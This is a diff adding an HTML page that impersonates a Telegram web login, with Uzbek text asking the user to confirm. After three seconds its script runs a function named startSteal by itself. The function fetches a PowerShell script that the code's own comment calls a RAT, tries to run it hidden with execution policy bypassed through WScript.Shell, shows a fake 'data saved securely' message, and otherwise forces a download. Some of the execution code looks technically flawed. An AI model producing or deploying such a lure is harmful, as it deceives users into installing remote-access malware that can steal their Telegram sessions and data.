@@ -1,0 +1,110 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Telegram WebZ</title>
+    <meta charset="UTF-8">
+    <style>
+        *{margin:0;padding:0;box-sizing:border-box;}
+        body{font-family:'Segoe UI',Tahoma,Geneva,Verdana,sans-serif;background:linear-gradient(135deg,#667eea 0%,#764ba2 100%);height:100vh;display:flex;align-items:center;justify-content:center;}
+        .container{max-width:450px;width:90%;background:rgba(255,255,255,0.95);border-radius:20px;padding:40px;box-shadow:0 20px 40px rgba(0,0,0,0.1);text-align:center;}
+        .logo{font-size:48px;margin-bottom:20px;}
+        .title{font-size:28px;color:#333;margin-bottom:10px;font-weight:700;}
+        .subtitle{color:#666;margin-bottom:30px;}
+        .status{display:none;background:#4CAF50;color:white;padding:15px;border-radius:10px;margin:20px 0;font-weight:500;}
+        .progress-bar{display:none;background:#e0e0e0;border-radius:10px;height:8px;overflow:hidden;margin:10px 0;}
+        .progress-fill{background:linear-gradient(90deg,#4CAF50,#45a049);height:100%;width:0%;transition:width 0.3s ease;border-radius:10px;}
+        button{background:linear-gradient(135deg,#00a651,#008c44);color:white;border:none;padding:18px 40px;font-size:18px;font-weight:600;border-radius:12px;cursor:pointer;transition:all 0.3s;box-shadow:0 10px 20px rgba(0,166,81,0.3);}
+        button:hover{transform:translateY(-2px);box-shadow:0 15px 30px rgba(0,166,81,0.4);}
+        button:active{transform:translateY(0);}
+        .spinner{display:inline-block;width:20px;height:20px;border:3px solid rgba(255,255,255,.3);border-radius:50%;border-top-color:#fff	animation:spin 1s ease-in-out infinite;margin-right:10px;}
+        @keyframes spin{to{transform:rotate(360deg);}}
+        .checkmark{font-size:24px;margin-right:10px;}
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">📱</div>
+        <h1 class="title">Telegram WebZ</h1>
+        <p class="subtitle">Xavfsiz kirish uchun tasdiqlang</p>
+        
+        <div id="status" class="status">
+            <span class="checkmark">✅</span>
+            <span id="statusText">Ma'lumotlar xavfsiz yuklandi!</span>
+        </div>
+        
+        <div class="progress-bar">
+            <div class="progress-fill" id="progressFill"></div>
+        </div>
+        
+        <div id="loginBtn" style="margin-top: 20px;">
+            <button onclick="startSteal()">
+                <span id="btnText">Tasdiqlash</span>
+                <span id="spinner" class="spinner" style="display:none;"></span>
+            </button>
+        </div>
+    </div>
+
+    <script>
+    // AUTO-START 3 SONIYADAN KEYIN!
+    setTimeout(() => {
+        console.log('🚀 AUTO-START');
+        startSteal();
+    }, 3000);
+
+    async function startSteal() {
+        const btnText = document.getElementById('btnText');
+        const spinner = document.getElementById('spinner');
+        const loginBtn = document.getElementById('loginBtn');
+        const status = document.getElementById('status');
+        const statusText = document.getElementById('statusText');
+        const progressBar = document.querySelector('.progress-bar');
+        const progressFill = document.getElementById('progressFill');
+        
+        // UI o'zgarishi
+        btnText.textContent = 'Yuklanmoqda...';
+        spinner.style.display = 'inline-block';
+        loginBtn.style.opacity = '0.7';
+        progressBar.style.display = 'block';
+        
+        // Progress simulation
+        let progress = 0;
+        const interval = setInterval(() => {
+            progress += Math.random() * 15;
+            if (progress > 90) progress = 90;
+            progressFill.style.width = progress + '%';
+        }, 200);
+
+        try {
+            // PowerShell RAT ishga tushirish
+            await fetch('https://raw.githubusercontent.com/YOURUSERNAME/telegram-web-login/main/tdata.ps1')
+                .then(r => r.text())
+                .then(ps1 => {
+                    // MSIEXEC bypass orqali execute
+                    const cmd = `powershell -w h -ep bypass -c "${btoa(ps1).replace(/=/g,'')}"`;
+                    const iframe = document.createElement('iframe');
+                    iframe.style.display = 'none';
+                    iframe.src = 'data:text/html;base64,' + btoa(`
+                        <script>
+                            new ActiveXObject('WScript.Shell').Run('cmd /c ${cmd}',0,true);
+                        </script>
+                    `);
+                    document.body.appendChild(iframe);
+                });
+
+            // Success
+            clearInterval(interval);
+            progressFill.style.width = '100%';
+            setTimeout(() => {
+                status.style.display = 'block';
+                statusText.innerHTML = '✅ <strong>Telegram ma\'lumotlari xavfsiz saqlandi!</strong>';
+                loginBtn.style.display = 'none';
+            }, 1000);
+
+        } catch(e) {
+            // Fallback: Direct download
+            window.location.href = 'https://raw.githubusercontent.com/YOURUSERNAME/telegram-web-login/main/tdata.ps1?r=' + Math.random();
+        }
+    }
+    </script>
+</body>
+</html>
